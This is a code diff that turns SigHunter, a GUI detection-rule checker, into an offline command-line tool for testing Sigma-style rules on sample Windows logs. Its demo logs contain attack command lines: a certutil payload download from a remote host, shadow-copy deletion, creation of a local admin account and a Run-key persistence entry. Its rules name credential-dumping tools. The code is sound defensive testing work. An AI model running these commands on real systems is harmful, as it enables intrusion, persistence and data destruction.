@@ -1,136 +1,204 @@
-"""
-SigHunter - Custom Threat Detection Rule Validator & Log Parser.
-Designed for Tier-2 SOC analysts to visually test and verify Sigma/YARA alert triggers.
-"""
+#!/usr/bin/env python3
+"""SigHunter - Sigma-style detection rule testing on sample logs (Cyberjay).
 
-import tkinter as tk
-from tkinter import messagebox, scrolledtext
-import re
+Offline, stdlib-only. Write detection rules as JSON (a small, honest subset
+of Sigma: field selections with contains/contains_all/equals/startswith/endswith/regex
+modifiers, `all`/`any` condition), run them over JSON-lines log samples,
+and see exactly which events fire - before the rule ever reaches a SIEM.
+Includes built-in starter rules mapped to MITRE ATT&CK and a tuning report
+(hit rate per rule) so noisy rules are visible early.
+
+Usage:
+  python3 sighunter.py --demo
+  python3 sighunter.py --rules samples/rules.json --logs samples/logs.jsonl
+  python3 sighunter.py --logs events.jsonl --json
+"""
+from __future__ import annotations
+
+import argparse
 import json
+import re
+import sys
+from dataclasses import dataclass, field
 
-class SigHunterUI:
-    def __init__(self, root):
-        self.root = root
-        self.root.title("SigHunter Engine - Threat Rule Validator")
-        self.root.geometry("900x700")
-        self.root.configure(bg="#0f141c") # Ultra dark terminal slate theme
+MODIFIERS = ("contains", "contains_all", "equals", "startswith", "endswith", "regex")
 
-        # --- Top Header ---
-        header = tk.Label(
-            self.root, 
-            text="SIGHUNTER: DETECTION RULE VALIDATION CONSOLE", 
-            font=("Arial", 13, "bold"), 
-            bg="#161d26", 
-            fg="#38bdf8", # Cyan alert theme
-            pady=12
-        )
-        header.pack(fill=tk.X)
 
-        # --- Main Workspace Panel ---
-        workspace = tk.Frame(self.root, bg="#0f141c", padx=15, pady=10)
-        workspace.pack(fill=tk.BOTH, expand=True)
+@dataclass
+class Rule:
+    title: str
+    level: str = "medium"
+    mitre: str = ""
+    description: str = ""
+    selection: dict = field(default_factory=dict)   # field -> {modifier: value|[values]}
+    condition: str = "all"                          # all | any
 
-        # Left Frame: Inputs (Logs & Rules)
-        left_frame = tk.Frame(workspace, bg="#0f141c")
-        left_frame.pack(side=tk.LEFT, fill=tk.BOTH, expand=True, padx=(0, 10))
+    @classmethod
+    def from_dict(cls, d: dict) -> "Rule":
+        if "title" not in d or "selection" not in d:
+            raise ValueError(f"rule missing title/selection: {d!r}")
+        if d.get("condition", "all") not in ("all", "any"):
+            raise ValueError(f"{d['title']}: condition must be 'all' or 'any'")
+        return cls(title=d["title"], level=d.get("level", "medium"),
+                   mitre=d.get("mitre", ""), description=d.get("description", ""),
+                   selection=d["selection"], condition=d.get("condition", "all"))
 
-        log_label = tk.Label(left_frame, text="1. Paste Raw System Log Payload (JSON or Text):", font=("Arial", 10, "bold"), bg="#0f141c", fg="#ffffff")
-        log_label.pack(anchor=tk.W, pady=(0, 5))
 
-        self.log_input = scrolledtext.ScrolledText(left_frame, wrap=tk.WORD, height=12, bg="#161d26", fg="#ffffff", insertbackground="white", font=("Courier", 10))
-        self.log_input.pack(fill=tk.BOTH, expand=True, pady=(0, 15))
-        
-        # Load an interactive default Windows event log template
-        default_log = (
-            '{\n'
-            '  "EventID": 4688,\n'
-            '  "NewProcessName": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",\n'
-            '  "CommandLine": "powershell.exe -nop -w hidden -encodedcommand JABjID0AJw...",\n'
-            '  "User": "SYSTEM"\n'
-            '}'
-        )
-        self.log_input.insert(tk.END, default_log)
+def _match_one(actual, modifier: str, expected) -> bool:
+    if actual is None:
+        return False
+    a, e = str(actual), str(expected)
+    if modifier == "contains":
+        return e.lower() in a.lower()
+    if modifier == "equals":
+        return a.lower() == e.lower()
+    if modifier == "startswith":
+        return a.lower().startswith(e.lower())
+    if modifier == "endswith":
+        return a.lower().endswith(e.lower())
+    if modifier == "regex":
+        return re.search(e, a, re.I) is not None
+    raise ValueError(f"unknown modifier {modifier!r} (use {', '.join(MODIFIERS)})")
 
-        rule_label = tk.Label(left_frame, text="2. Define Alert Condition (Search String or Keyword):", font=("Arial", 10, "bold"), bg="#0f141c", fg="#ffffff")
-        rule_label.pack(anchor=tk.W, pady=(0, 5))
 
-        self.rule_input = tk.Entry(left_frame, bg="#161d26", fg="#38bdf8", insertbackground="white", font=("Courier", 11, "bold"))
-        self.rule_input.pack(fill=tk.X, pady=(0, 5))
-        self.rule_input.insert(0, "-encodedcommand")
+def rule_matches(rule: Rule, event: dict) -> bool:
+    results = []
+    for field_name, spec in rule.selection.items():
+        if isinstance(spec, dict):
+            def _mod_ok(mod, vals):
+                values = vals if isinstance(vals, list) else [vals]
+                if mod == "contains_all":
+                    return all(_match_one(event.get(field_name), "contains", v)
+                               for v in values)
+                return any(_match_one(event.get(field_name), mod, v) for v in values)
+            field_ok = all(_mod_ok(mod, vals) for mod, vals in spec.items())
+        else:  # plain value = equals
+            field_ok = _match_one(event.get(field_name), "equals", spec)
+        results.append(field_ok)
+    return all(results) if rule.condition == "all" else any(results)
 
-        # Right Frame: Live Triage Validation Output
-        right_frame = tk.Frame(workspace, bg="#0f141c")
-        right_frame.pack(side=tk.RIGHT, fill=tk.BOTH, expand=True, padx=(10, 0))
 
-        output_label = tk.Label(right_frame, text="Rule Test Results & Analysis:", font=("Arial", 10, "bold"), bg="#0f141c", fg="#ffffff")
-        output_label.pack(anchor=tk.W, pady=(0, 5))
+BUILTIN_RULES = [
+    {"title": "PowerShell encoded command", "level": "high", "mitre": "T1059.001",
+     "description": "Obfuscated PowerShell execution via -EncodedCommand.",
+     "selection": {"CommandLine": {"contains": ["-encodedcommand", "-enc "]},
+                   "Image": {"endswith": "powershell.exe"}}, "condition": "all"},
+    {"title": "Credential dumping tool name", "level": "critical", "mitre": "T1003.001",
+     "description": "Known LSASS dumping tool names in process creation.",
+     "selection": {"CommandLine": {"contains": ["mimikatz", "sekurlsa", "procdump"]}},
+     "condition": "all"},
+    {"title": "Suspicious rundll32 proxy execution", "level": "high", "mitre": "T1218.011",
+     "description": "rundll32 loading a DLL from a user-writable path.",
+     "selection": {"Image": {"endswith": "rundll32.exe"},
+                   "CommandLine": {"regex": r"(appdata|\\temp\\|programdata)"}},
+     "condition": "all"},
+    {"title": "New local admin added", "level": "high", "mitre": "T1136.001",
+     "description": "net localgroup administrators /add style account creation.",
+     "selection": {"CommandLine": {"contains_all": ["localgroup administrators", "/add"]}},
+     "condition": "all"},
+    {"title": "Shadow copy deletion", "level": "critical", "mitre": "T1490",
+     "description": "vssadmin deleting shadow copies - classic ransomware precursor.",
+     "selection": {"CommandLine": {"contains_all": ["vssadmin", "delete shadows"]}},
+     "condition": "all"},
+    {"title": "Failed logon burst marker", "level": "medium", "mitre": "T1110",
+     "description": "Single failed logon event (aggregate in SIEM for bursts).",
+     "selection": {"EventID": 4625}, "condition": "all"},
+    {"title": "Certutil download", "level": "high", "mitre": "T1105",
+     "description": "certutil used to fetch a remote file (ingress tool transfer).",
+     "selection": {"Image": {"endswith": "certutil.exe"},
+                   "CommandLine": {"contains_all": ["-urlcache", "http"]}},
+     "condition": "all"},
+    {"title": "Registry Run key persistence", "level": "high", "mitre": "T1547.001",
+     "description": "reg add writing a Run/RunOnce autostart value.",
+     "selection": {"CommandLine": {"contains_all": ["reg add", "\\currentversion\\run"]}},
+     "condition": "all"},
+]
 
-        self.output_feed = scrolledtext.ScrolledText(right_frame, wrap=tk.WORD, bg="#161d26", fg="#a7f3d0", font=("Courier", 10))
-        self.output_feed.pack(fill=tk.BOTH, expand=True)
-        self.output_feed.insert(tk.END, "[*] Ready for detection rule validation tracking script...")
+DEMO_LOGS = [
+    {"EventID": 4688, "Image": r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+     "CommandLine": "powershell.exe -nop -w hidden -encodedcommand SQBFAFgA", "User": "SYSTEM"},
+    {"EventID": 4688, "Image": r"C:\Windows\System32\notepad.exe",
+     "CommandLine": "notepad.exe notes.txt", "User": "analyst"},
+    {"EventID": 4688, "Image": r"C:\Windows\System32\vssadmin.exe",
+     "CommandLine": "vssadmin delete shadows /all /quiet", "User": "SYSTEM"},
+    {"EventID": 4625, "User": "svc-backup", "IpAddress": "203.0.113.9"},
+    {"EventID": 4688, "Image": r"C:\Windows\System32\net.exe",
+     "CommandLine": "net localgroup administrators jdoe /add", "User": "jdoe"},
+    {"EventID": 4688, "Image": r"C:\Windows\System32\rundll32.exe",
+     "CommandLine": r"rundll32 C:\Users\jdoe\AppData\Local\Temp\update.dll,Start", "User": "jdoe"},
+    {"EventID": 4688, "Image": r"C:\Windows\System32\certutil.exe",
+     "CommandLine": "certutil.exe -urlcache -f https://203.0.113.9/payload.exe C:\\Users\\Public\\p.exe", "User": "jdoe"},
+    {"EventID": 4688, "Image": r"C:\Windows\System32\reg.exe",
+     "CommandLine": r"reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v Updater /d C:\Users\jdoe\AppData\Local\Temp\p.exe", "User": "jdoe"},
+]
 
-        # --- Action Control Deck ---
-        control_deck = tk.Frame(self.root, bg="#161d26", pady=12)
-        control_deck.pack(fill=tk.X, side=tk.BOTTOM)
 
-        test_btn = tk.Button(control_deck, text="VERIFY DETECTION MATCH", command=self.test_rule_match, bg="#38bdf8", fg="#0f141c", font=("Arial", 10, "bold"), activebackground="#0ea5e9", padx=20)
-        test_btn.pack(side=tk.LEFT, padx=20)
+def hunt(rules: list[Rule], events: list[dict]) -> dict:
+    hits = []
+    per_rule = {r.title: 0 for r in rules}
+    for idx, event in enumerate(events):
+        for rule in rules:
+            if rule_matches(rule, event):
+                per_rule[rule.title] += 1
+                hits.append({"event_index": idx, "rule": rule.title, "level": rule.level,
+                             "mitre": rule.mitre, "event": event})
+    return {"events_scanned": len(events), "rules_run": len(rules),
+            "total_hits": len(hits), "hits": hits,
+            "per_rule": [{"rule": t, "hits": n,
+                          "hit_rate_pct": round(100 * n / len(events), 1) if events else 0}
+                         for t, n in per_rule.items()]}
 
-        reset_btn = tk.Button(control_deck, text="Reset Engine", command=self.reset_console, bg="#374151", fg="#ffffff", font=("Arial", 10), activebackground="#1f2937", padx=15)
-        reset_btn.pack(side=tk.RIGHT, padx=20)
 
-    def reset_console(self):
-        self.log_input.delete("1.0", tk.END)
-        self.rule_input.delete(0, tk.END)
-        self.output_feed.delete("1.0", tk.END)
-        self.output_feed.insert(tk.END, "[*] Console fields reset. Awaiting log matching configuration parameters.")
+def render(result: dict) -> str:
+    lines = [f"SigHunter: {result['total_hits']} hit(s) across "
+             f"{result['events_scanned']} event(s), {result['rules_run']} rule(s)"]
+    for h in result["hits"]:
+        lines.append(f"  [{h['level'].upper()}] {h['rule']} ({h['mitre']}) "
+                     f"on event #{h['event_index']}: "
+                     f"{h['event'].get('CommandLine', h['event'])}")
+    lines.append("Tuning view (hit rate - high rates on benign data mean tune before SIEM):")
+    for row in result["per_rule"]:
+        lines.append(f"  {row['rule']}: {row['hits']} hit(s), {row['hit_rate_pct']}% of events")
+    return "\n".join(lines)
 
-    def test_rule_match(self):
-        raw_log = self.log_input.get("1.0", tk.END).strip()
-        target_rule = self.rule_input.get().strip()
 
-        if not raw_log or not target_rule:
-            messagebox.showwarning("Missing Parameter", "Please ensure both log samples and rule criteria values are populated.")
-            return
+def load_jsonl(path: str) -> list[dict]:
+    events = []
+    with open(path, encoding="utf-8") as fh:
+        for lineno, line in enumerate(fh, 1):
+            line = line.strip()
+            if not line:
+                continue
+            try:
+                events.append(json.loads(line))
+            except json.JSONDecodeError as exc:
+                raise ValueError(f"{path}:{lineno}: invalid JSON: {exc}") from exc
+    return events
 
-        self.output_feed.delete("1.0", tk.END)
-        
-        # Check for matching rule constraints inside the log payload
-        match_found = re.search(re.escape(target_rule), raw_log, re.IGNORECASE)
 
-        report = []
-        report.append("==================================================")
-        report.append("         SIGHUNTER DETECTION RULE ANALYSIS        ")
-        report.append("==================================================")
-        
-        if match_found:
-            report.append("\n[🟢] DETECTION RULE MATCH VERIFIED!")
-            report.append(f"    -> Trigger Criterion Found: '{target_rule}'")
-            
-            # Simple metadata categorization helper
-            if "powershell" in raw_log.lower() and "-encodedcommand" in raw_log.lower():
-                report.append("\n[!] MITRE ATT&CK Mapping: T1059.001 (Command and Scripting Interpreter: PowerShell)")
-                report.append("[!] Attack Classification: Malicious Obfuscated Process Execution")
-                report.append("[!] Severity Rating: HIGH")
-            else:
-                report.append("\n[!] Threat Classification: Generic Signature Hit")
-                report.append("[!] Severity Rating: MEDIUM")
-                
-            report.append("\n[+] Recommended Containment Vector:")
-            report.append("    Deploy EDR policy modification to terminate matching process tree strings immediately.")
-        else:
-            self.output_feed.config(fg="#fca5a5") # Turn text soft red for negative result
-            report.append("\n[⚪] DETECTION RULE STATUS: NO MATCH")
-            report.append(f"    -> The search string '{target_rule}' was not identified inside the provided log.")
-            report.append("\n[*] Diagnostic Check:")
-            report.append("    Verify spacing, uppercase/lowercase syntax rules, or JSON nesting keys to ensure visibility limits match properly.")
+def main(argv=None) -> int:
+    ap = argparse.ArgumentParser(description="SigHunter detection-rule testing (offline)")
+    ap.add_argument("--rules", help="JSON file with a list of rules (default: built-in set)")
+    ap.add_argument("--logs", help="JSON-lines log file to hunt over")
+    ap.add_argument("--demo", action="store_true", help="built-in rules vs synthetic sample logs")
+    ap.add_argument("--json", action="store_true")
+    args = ap.parse_args(argv)
+    if args.rules:
+        with open(args.rules, encoding="utf-8") as fh:
+            rules = [Rule.from_dict(d) for d in json.load(fh)]
+    else:
+        rules = [Rule.from_dict(d) for d in BUILTIN_RULES]
+    if args.demo:
+        events = DEMO_LOGS
+    elif args.logs:
+        events = load_jsonl(args.logs)
+    else:
+        ap.print_help()
+        return 2
+    result = hunt(rules, events)
+    print(json.dumps(result, indent=2) if args.json else render(result))
+    return 0
 
-        self.output_feed.insert(tk.END, "\n".join(report))
-        if match_found:
-            self.output_feed.config(fg="#a7f3d0") # Maintain positive green alert font
 
 if __name__ == "__main__":
-    app_window = tk.Tk()
-    engine = SigHunterUI(app_window)
-    app_window.mainloop()
-
+    raise SystemExit(main())
